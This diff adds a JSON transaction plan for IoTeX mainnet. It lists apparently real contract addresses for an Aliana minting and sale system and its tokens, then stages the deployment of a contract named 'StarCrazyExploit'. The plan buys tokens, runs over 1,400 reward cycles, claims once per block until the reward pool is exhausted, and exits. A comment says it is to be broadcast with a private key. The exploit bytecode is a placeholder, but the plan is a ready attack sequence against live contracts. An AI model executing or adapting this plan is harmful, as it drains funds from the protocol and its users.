@@ -1,0 +1,24 @@
+{
+  "note": "Template only; no private keys, signatures, nonces, or key-bearing URLs. Broadcast only via guarded forge script/run.sh with env PRIVATE_KEY.",
+  "chain_id": 4689,
+  "contracts": {
+    "AlianaMinting_v1": "0xdAE9c3b046171c0f5f8B295655b1bcB92C245938",
+    "GFT": "0x17Df9fBFC1CdAB0f90eDDC318C4f6FcADA730cf2",
+    "GFA": "0xEc0cd5c1D61943A195bcA7b381dc60F9F545A540",
+    "AlianaSale": "0xCf5868F75c5d693a60Be343DDab4deD0eEBDBFc7",
+    "MimoV2Router": "0x147CdAe2BF7e809b9789aD0765899c06B361C5cE",
+    "MimoV2Pair_GFT_WIOTX": "0x53bdD401A871bD0F84e94619edCc0c24489D4AaB",
+    "WIOTX": "0xA00744882684C3e4747faEFD68D283eA44099D03"
+  },
+  "steps": [
+    {"stage": "deploy", "to": null, "data": "0x<StarCrazyExploit creation bytecode>", "value": "0"},
+    {"stage": "buy", "to": "<exploit>", "function": "buyTokens()", "value_wei": "17000000000000000000000"},
+    {"stage": "deposit", "to": "<exploit>", "function": "depositA()", "value": "0"},
+    {"stage": "cycles-main", "to": "<exploit>", "function": "runCycles(uint256,uint256,uint16)", "args": ["6685970", "6745456", "6"], "repeat": 1406},
+    {"stage": "cycles-585", "to": "<exploit>", "function": "runCycles(uint256,uint256,uint16)", "args": ["6746208", "6745456", "6"], "repeat": 5},
+    {"stage": "cycles-427", "to": "<exploit>", "function": "runCycles(uint256,uint256,uint16)", "args": ["6748118", "6745456", "6"], "repeat": 2},
+    {"stage": "cycles-915", "to": "<exploit>", "function": "runCycles(uint256,uint256,uint16)", "args": ["6746209", "6745456", "5"], "repeat": 1},
+    {"stage": "claims", "to": "<exploit>", "function": "claim()", "repeat": "one per block until rewardToDistribute exhausted (~238)"},
+    {"stage": "exit", "to": "<exploit>", "function": "exitAll()"}
+  ]
+}
